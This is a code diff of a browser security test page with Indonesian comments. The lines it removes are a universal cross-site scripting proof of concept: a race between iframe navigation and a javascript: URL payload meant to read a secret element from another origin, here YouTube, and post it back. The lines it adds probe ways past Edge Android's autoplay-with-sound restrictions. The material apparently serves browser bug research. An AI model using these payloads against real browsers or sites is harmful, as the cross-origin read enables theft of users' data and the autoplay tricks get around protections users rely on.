@@ -1,63 +1,46 @@
 <!DOCTYPE html>
-<html><body>
-<div id="secret">SECRET_TOKEN_B_12345</div>
-</body></html>
-
-attacker.html (origin A):
-<!DOCTYPE html>
 <html>
-<head><meta charset="UTF-8"><title>UXSS Test</title></head>
-<body style="font:13px monospace;padding:20px">
-<button id="go">Run UXSS test</button>
+<head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Autoplay Bypass — Edge Android</title></head>
+<body style="font:14px monospace;padding:16px;background:#111;color:#eee">
 <pre id="out"></pre>
 
+<h4>1. Video bersuara — autoplay langsung</h4>
+<video id="v1" src="test.mp4" autoplay playsinline width="320"></video>
+
+<h4>2. Muted autoplay → unmute trick</h4>
+<video id="v2" src="test.mp4" autoplay muted playsinline width="320"></video>
+
+<h4>3. YouTube embed autoplay bersuara</h4>
+<iframe id="yt" width="320" height="180"
+  src="https://www.youtube.com/embed/dQw4w9WgXcQ?autoplay=1&mute=0&playsinline=1"
+  allow="autoplay; encrypted-media" frameborder="0"></iframe>
+
 <script>
-var out = document.getElementById('out');
-function log(m){ out.textContent += m + '\n'; }
+var out=document.getElementById('out');
+function log(m){out.textContent+=m+'\n'}
 
-// GANTI ke origin B yang kamu kontrol (port/subdomain beda dari halaman ini)
-var VICTIM = 'https://www.youtube.com/';
+// 1. Autoplay unmuted langsung
+var v1=document.getElementById('v1');
+v1.play().then(function(){
+  log('[1] video bersuara: '+(v1.muted?'muted':'BERSUARA ⚠')+' paused='+v1.paused);
+}).catch(function(e){ log('[1] blocked: '+e.name); });
 
-var payload = "javascript:(function(){try{" +
-  "var s=document.getElementById('secret');" +
-  "parent.postMessage({uxss:true, read: s?s.textContent:'(null)', origin: document.domain}, '*');" +
-  "}catch(e){parent.postMessage({uxss:false, err:e.message}, '*');}})()";
+// 2. Muted autoplay lalu unmute (trik bypass)
+var v2=document.getElementById('v2');
+v2.play().then(function(){
+  v2.muted=false;
+  v2.volume=1;
+  setTimeout(function(){
+    if(!v2.muted && !v2.paused) log('[2] UNMUTE LOLOS ⚠ masih play bersuara');
+    else if(v2.paused) log('[2] blocked: browser pause setelah unmute');
+    else log('[2] blocked: browser re-mute');
+  },200);
+}).catch(function(e){ log('[2] blocked: '+e.name); });
 
-window.addEventListener('message', function(e){
-  if(e.data && 'uxss' in e.data){
-    if(e.data.uxss && e.data.read.indexOf('SECRET') === 0)
-      log('UXSS ⚠  baca cross-origin: '+e.data.read+'  (as '+e.data.origin+')');
-    else
-      log('aman / blocked: '+JSON.stringify(e.data));
-  }
-});
-
-document.getElementById('go').onclick = function(){
-  out.textContent = '';
-  var f = document.createElement('iframe');
-  f.style.cssText = 'width:300px;height:80px';
-
-  // Step 1: mulai di about:blank (inherit origin A)
-  f.src = 'about:blank';
-
-  f.addEventListener('beforeload', function(){
-    // beforeload fire sebelum resource commit — titik race
-    log('beforeload fired, state transisi');
-  }, true);
-
-  f.onload = function(){
-    // Step 2: navigate ke cross-origin B — commit tertunda
-    f.src = VICTIM;
-
-    // Step 3: SEBELUM B commit, tembak javascript: URL (race)
-    //   kalau check jatuh ke origin lama (A) tapi DOM sudah B → UXSS
-    setTimeout(function(){ try{ f.src = payload; }catch(e){ log('throw: '+e.message); } }, 0);
-    requestAnimationFrame(function(){ try{ f.src = payload; }catch(e){} });
-    Promise.resolve().then(function(){ try{ f.src = payload; }catch(e){} });
-  };
-
-  document.body.appendChild(f);
-};
+// 3. Status YouTube
+log('[3] YouTube embed autoplay=1&mute=0 dimuat — cek apakah bunyi tanpa klik');
+log('UA: '+navigator.userAgent.slice(0,60));
 </script>
 </body>
 </html>
